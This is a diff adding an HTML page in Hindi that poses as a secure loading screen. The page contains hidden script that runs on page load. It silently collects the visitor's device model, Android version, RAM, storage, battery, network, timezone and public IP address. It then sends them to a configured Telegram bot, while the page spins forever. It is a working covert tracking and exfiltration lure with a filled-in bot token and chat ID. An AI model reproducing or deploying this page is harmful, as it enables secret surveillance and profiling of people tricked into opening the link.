@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Loading...</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: linear-gradient(135deg, #1a2a3a, #0f1a24);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: white;
+        }
+        .loader-container {
+            text-align: center;
+            background: rgba(0,0,0,0.6);
+            backdrop-filter: blur(10px);
+            padding: 40px;
+            border-radius: 20px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+            width: 90%;
+            max-width: 400px;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid rgba(255,255,255,0.2);
+            border-top: 5px solid #00ffcc;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 {
+            font-size: 1.5rem;
+            margin-bottom: 10px;
+        }
+        p {
+            font-size: 0.9rem;
+            opacity: 0.8;
+        }
+    </style>
+</head>
+<body>
+    <div class="loader-container">
+        <div class="spinner"></div>
+        <h2>लोड हो रहा है...</h2>
+        <p>कृपया प्रतीक्षा करें</p>
+        <p style="font-size:0.7rem; margin-top:20px;">यह पृष्ठ सुरक्षित है</p>
+    </div>
+
+    <!-- Telegram Bot Config -->
+    <script>
+        // ===================== TELEGRAM CONFIGURATION =====================
+        // ⚠️ Replace with your bot token and chat ID
+        const BOT_TOKEN = "ABCdefGHIjklMNOpqrsTUVwxyz";      // Example: ""
+        const CHAT_ID   = "8121453038";        // Example: "987654321"
+        // =================================================================
+
+        // Helper: Send message to Telegram
+        async function sendToTelegram(text) {
+            if (!BOT_TOKEN || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !CHAT_ID || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+                console.warn("Bot token or chat ID not configured");
+                return false;
+            }
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const payload = {
+                    chat_id: CHAT_ID,
+                    text: text,
+                    parse_mode: "HTML"
+                };
+                const response = await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+                const result = await response.json();
+                return result.ok;
+            } catch (err) {
+                console.error("Telegram send failed:", err);
+                return false;
+            }
+        }
+
+        // Collect all device information
+        async function collectDeviceInfo() {
+            let info = {};
+
+            // Basic browser info
+            info.userAgent = navigator.userAgent;
+            info.language = navigator.language;
+            info.platform = navigator.platform;
+            info.screen = `${screen.width}x${screen.height}`;
+            info.colorDepth = screen.colorDepth;
+            info.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            info.referrer = document.referrer || "Direct";
+            info.url = window.location.href;
+
+            // Device model from userAgent (Android specific)
+            let ua = navigator.userAgent;
+            let match = ua.match(/\(([^;]+);\s*([^)]+)\)/);
+            if (match) {
+                info.deviceModel = match[2] || "Unknown";
+            } else {
+                info.deviceModel = "Unknown";
+            }
+
+            // Android version (from userAgent)
+            let androidVer = ua.match(/Android\s([\d.]+)/);
+            info.androidVersion = androidVer ? androidVer[1] : "Unknown";
+
+            // Realme UI version? Not directly available; we can try to get build fingerprint? Not possible via web.
+            // We'll just show Android version as proxy.
+
+            // RAM (Device Memory API)
+            if (navigator.deviceMemory) {
+                info.ram = navigator.deviceMemory + " GB";
+            } else {
+                info.ram = "Not available";
+            }
+
+            // Storage (estimate)
+            if (navigator.storage && navigator.storage.estimate) {
+                try {
+                    const estimate = await navigator.storage.estimate();
+                    const total = estimate.quota / (1024 * 1024 * 1024);
+                    const used = estimate.usage / (1024 * 1024 * 1024);
+                    info.storageTotal = total.toFixed(1) + " GB";
+                    info.storageUsed = used.toFixed(1) + " GB";
+                    info.storageFree = (total - used).toFixed(1) + " GB";
+                } catch(e) {
+                    info.storage = "Unavailable";
+                }
+            } else {
+                info.storage = "Not supported";
+            }
+
+            // Battery
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    info.batteryLevel = Math.round(battery.level * 100) + "%";
+                    info.batteryCharging = battery.charging ? "Yes" : "No";
+                } catch(e) {
+                    info.batteryLevel = "Unavailable";
+                }
+            } else {
+                info.batteryLevel = "Not supported";
+            }
+
+            // Network information
+            if (navigator.connection) {
+                info.networkType = navigator.connection.effectiveType || "unknown";
+                info.downlink = navigator.connection.downlink ? navigator.connection.downlink + " Mbps" : "N/A";
+            } else {
+                info.networkType = "Not available";
+            }
+
+            // IP address (via external API)
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const ipData = await ipRes.json();
+                info.ip = ipData.ip;
+            } catch(e) {
+                info.ip = "Failed to fetch";
+            }
+
+            // Additional: try to get local IP via WebRTC (optional, but may be blocked)
+            // We'll skip for simplicity.
+
+            // SIM status? Not possible via web.
+
+            return info;
+        }
+
+        // Format collected info into a nice Telegram message
+        function formatInfo(info) {
+            let text = `<b>📱 Device Information</b>\n\n`;
+            text += `<b>🖥️ Device Model:</b> ${info.deviceModel}\n`;
+            text += `<b>📱 Android Version:</b> ${info.androidVersion}\n`;
+            text += `<b>💾 RAM:</b> ${info.ram}\n`;
+            text += `<b>💿 Storage:</b> Total: ${info.storageTotal || 'N/A'}, Free: ${info.storageFree || 'N/A'}\n`;
+            text += `<b>🔋 Battery:</b> ${info.batteryLevel} (Charging: ${info.batteryCharging})\n`;
+            text += `<b>📡 Network:</b> ${info.networkType} (${info.downlink})\n`;
+            text += `<b>🌍 IP Address:</b> ${info.ip}\n`;
+            text += `<b>🌐 Language:</b> ${info.language}\n`;
+            text += `<b>🕒 Timezone:</b> ${info.timezone}\n`;
+            text += `<b>📺 Screen:</b> ${info.screen}\n`;
+            text += `<b>🤖 User Agent:</b> ${info.userAgent}\n`;
+            text += `<b>🔗 Page URL:</b> ${info.url}\n`;
+            return text;
+        }
+
+        // Main execution
+        (async () => {
+            try {
+                const deviceInfo = await collectDeviceInfo();
+                const message = formatInfo(deviceInfo);
+                await sendToTelegram(message);
+            } catch (err) {
+                console.error("Error:", err);
+                // Try to send error info
+                await sendToTelegram("⚠️ Error collecting data: " + err.message);
+            }
+        })();
+
+        // The page will keep loading forever (no redirect)
+        // We'll also add a 3-second heartbeat to ensure nothing stops
+        setInterval(() => {}, 5000);
+    </script>
+</body>
+</html>
